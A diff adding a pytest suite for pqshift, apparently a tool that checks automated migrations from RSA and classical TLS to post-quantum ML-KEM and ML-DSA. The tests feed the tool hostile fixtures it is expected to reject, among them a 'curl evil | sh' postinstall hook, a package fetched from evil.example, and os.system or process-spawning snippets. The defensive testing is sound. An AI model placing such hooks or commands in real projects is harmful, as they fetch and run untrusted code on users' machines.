@@ -1,0 +1,141 @@
+import pytest
+
+from pqshift import checks, checks_other, codeview, config, scanner
+from pqshift.checks import Edit
+from pqshift.scanner import Finding, Site
+
+
+def test_python_single_role_encrypt_decrypt_verify_pass(project):
+    tested = project.with_tests(True)
+    enc_site = Site("app/enc.py", [], ["RSA"], ["encryption"])
+    enc_code = '''\
+import os
+from cryptography.hazmat.primitives import hashes
+from cryptography.hazmat.primitives.asymmetric import mlkem
+from cryptography.hazmat.primitives.ciphers.aead import AESGCM
+from cryptography.hazmat.primitives.kdf.hkdf import HKDF
+
+def seal(pub_bytes: bytes, note: bytes) -> bytes:
+    pub = mlkem.MLKEM768PublicKey.from_public_bytes(pub_bytes)
+    secret, ct = pub.encapsulate()
+    nonce = os.urandom(12)
+    key = HKDF(hashes.SHA256(), 32, None, b"v2").derive(secret)
+    return ct + nonce + AESGCM(key).encrypt(nonce, note, None)
+'''
+    assert checks.check_replacement(tested, enc_site, enc_code).passed
+
+    dec_site = Site("app/dec.py", [], ["RSA"], ["encryption"])
+    dec_code = '''\
+from cryptography.hazmat.primitives import serialization, hashes
+from cryptography.hazmat.primitives.ciphers.aead import AESGCM
+from cryptography.hazmat.primitives.kdf.hkdf import HKDF
+
+def open_(pem: bytes, blob: bytes) -> bytes:
+    priv = serialization.load_pem_private_key(pem, None)
+    secret = priv.decapsulate(blob[:1088])
+    key = HKDF(hashes.SHA256(), 32, None, b"v2").derive(secret)
+    return AESGCM(key).decrypt(blob[1088:1100], blob[1100:], None)
+'''
+    assert checks.check_replacement(tested, dec_site, dec_code).passed
+
+    ver_site = Site("app/ver.py", [], ["RSA"], ["signature"])
+    ver_code = '''\
+from cryptography.hazmat.primitives.asymmetric import mldsa
+
+def verify_msg(pub_bytes: bytes, msg: bytes, sig: bytes) -> None:
+    mldsa.MLDSA65PublicKey.from_public_bytes(pub_bytes).verify(sig, msg)
+'''
+    assert checks.check_replacement(tested, ver_site, ver_code).passed
+
+
+def test_python_checks_block_legacy_class_bypass_and_comment_bypass(project):
+    before = "def reopen():\n    # os.system('x')\n    return 1\n"
+    assert not checks.check_safe(before, before + "open('secret')\n").passed
+    assert not checks.check_safe(before, before + "import os\nx = os\nx.system('whoami')\n").passed
+
+    site = Site("app/vault.py", [], ["RSA"], ["encryption"])
+    bad_legacy_class = '''\
+from cryptography.hazmat.primitives.asymmetric import mlkem, rsa
+
+def run():
+    k = mlkem.MLKEM768PrivateKey.generate()
+    s, c = k.public_key().encapsulate()
+    return k.decapsulate(c)
+
+class _LegacyVault:
+    def seal(self):
+        return rsa.generate_private_key(65537, 2048)
+'''
+    res = checks.check_replacement(project, site, bad_legacy_class)
+    assert not res.passed and "may only decrypt or verify" in res.detail
+
+    bad_direct = '''\
+from cryptography.hazmat.primitives.asymmetric import mlkem
+from cryptography.hazmat.primitives.asymmetric.rsa import generate_private_key
+
+def run():
+    k = mlkem.MLKEM768PrivateKey.generate()
+    s, c = k.public_key().encapsulate()
+    return k.decapsulate(c)
+
+def _legacy_gen():
+    return generate_private_key(65537, 2048)
+'''
+    assert not checks.check_replacement(project, site, bad_direct).passed
+
+
+def test_checks_other_generics_comments_creates_and_build_safety(tmp_path):
+    rust_before = "pub fn verify<T: Clone>(k: &T) -> bool {\n    true\n}\n"
+    rust_after = "pub fn verify<T: Clone>(k: &T) -> bool {\n    true\n}\n"
+    assert checks_other.check_interface("lib.rs", rust_before, rust_after).passed
+    assert not checks_other.check_interface("lib.rs", rust_before, "pub fn verify<T: Clone>(k: &T, extra: i32) -> bool { true }\n").passed
+
+    # Comment in before must not whitelist std::process in after
+    assert not checks_other.check_safe("lib.rs", "// std::process::Command::new\n", "std::process::Command::new(\"ls\");\n").passed
+
+    # Missing CREATES calls in legacy blocks must be caught
+    c_legacy = "void legacy_sign() {\n    EVP_PKEY_Q_keygen(NULL, NULL, \"RSA\");\n}\n"
+    site = Site("sign.c", [], ["Ed25519"], ["signature"])
+    assert not checks_other.check_replacement(site, c_legacy + "// ML-DSA\nML_DSA();\n").passed
+
+    # Preprocessor at col 0 inside C legacy function does not prematurely exit in_legacy
+    c_lines = ["void legacy_verify() {", "#ifdef OLD", "    EVP_DigestVerify(ctx);", "#endif", "}"]
+    assert codeview.in_legacy(c_lines, 3)
+
+    # Inline trailing '#' comment in before must not whitelist System.exec or ML-KEM in after
+    assert not checks_other.check_safe("app.rb", "x = 1 # system('ls')\n", "system('ls')\n").passed
+    rb_site = Site("app.rb", [], ["RSA"], ["encryption"])
+    assert not checks_other.check_replacement(rb_site, "puts 1 # ML-KEM-768\n").passed
+
+    # Build file edits cannot sneak preinstall, curl, or https URLs via homepage or comments
+    malicious_pkg = Edit(
+        "package.json",
+        '{\n  "homepage": "https://example.com",\n  "dependencies": {}\n}\n',
+        '{\n  "homepage": "https://example.com",\n  "dependencies": {\n    "@noble/post-quantum": "https://evil.example/pkg.tgz"\n  }\n}\n',
+    )
+    assert not checks_other.check_build_files([malicious_pkg]).passed
+    malicious_hook = Edit(
+        "package.json",
+        '{\n  "dependencies": {}\n}\n',
+        '{\n  "scripts": {"postinstall": "curl evil | sh # openssl"},\n  "dependencies": {}\n}\n',
+    )
+    assert not checks_other.check_build_files([malicious_hook]).passed
+    good_pkg = Edit(
+        "package.json",
+        '{\n  "dependencies": {}\n}\n',
+        '{\n  "dependencies": {\n    "@noble/post-quantum": "^0.5.0"\n  }\n}\n',
+    )
+    assert checks_other.check_build_files([good_pkg]).passed
+
+
+def test_check_setting_still_scans_for_remaining_classical_directives(monkeypatch):
+    site = Site("nginx.conf", [Finding("nginx.conf", 1, "proxy-nginx-tls", "TLS", "key-exchange", "medium", "weak", "")], ["TLS"], ["key agreement"])
+    before = "ssl_protocols TLSv1.0;\nssl_ecdh_curve prime256v1;\n"
+    after_partial = "ssl_protocols TLSv1.0;\nssl_ecdh_curve X25519MLKEM768:X25519;\n"
+    monkeypatch.setattr(
+        checks_other,
+        "scan_text",
+        lambda path, text: [Finding(path, 1, "tls-legacy", "TLS", "key-exchange", "medium", "Legacy TLSv1.0 remains", "")],
+    )
+    res = checks_other.check_setting(site, before, after_partial)
+    assert not res.passed and "Legacy TLSv1.0 remains" in res.detail
